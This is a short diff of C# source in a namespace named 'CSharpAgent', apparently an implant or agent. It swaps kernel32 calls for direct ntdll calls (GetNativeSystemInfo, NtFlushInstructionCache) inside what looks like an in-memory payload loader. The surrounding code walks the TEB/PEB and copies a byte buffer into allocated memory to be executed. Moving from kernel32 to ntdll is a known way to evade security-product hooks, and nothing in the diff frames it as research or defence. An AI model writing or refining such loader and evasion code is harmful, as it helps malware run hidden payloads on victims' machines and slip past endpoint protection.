@@ -20,12 +20,8 @@ namespace CSharpAgent
             if(!NtdllApi.TryCreateNtdll(out ntdll))
                 throw new InvalidOperationException("Failed to create Ntdll instance");
 
-            Kernel32 k32;
-            if(!Kernel32.TryCreateKernel32(out k32))
-                throw new InvalidOperationException("Failed to create Kernel32 instance");
-
             SYSTEM_INFO sysInfo = new SYSTEM_INFO();
-            k32.GetNativeSystemInfo(ref sysInfo);
+            ntdll.GetNativeSystemInfo(ref sysInfo);
             bool isArm64 = sysInfo.wProcessorArchitecture == 12 && IntPtr.Size == 8;
             IntPtr tebAddress = PebWalker.GetTebAddress();
           
@@ -59,7 +55,7 @@ namespace CSharpAgent
             Marshal.Copy(bytes, 0, pMemory, bytes.Length);
 
             if (isArm64)
-               k32.FlushInstructionCache(new IntPtr(-1), pMemory, (UIntPtr)bytes.Length);
+               ntdll.NtFlushInstructionCache(new IntPtr(-1), pMemory, (UIntPtr)bytes.Length);
 
             IntPtr parametersMemory = Marshal.AllocHGlobal(Marshal.SizeOf(typeof(Parameters)));
             Parameters parameters = new Parameters
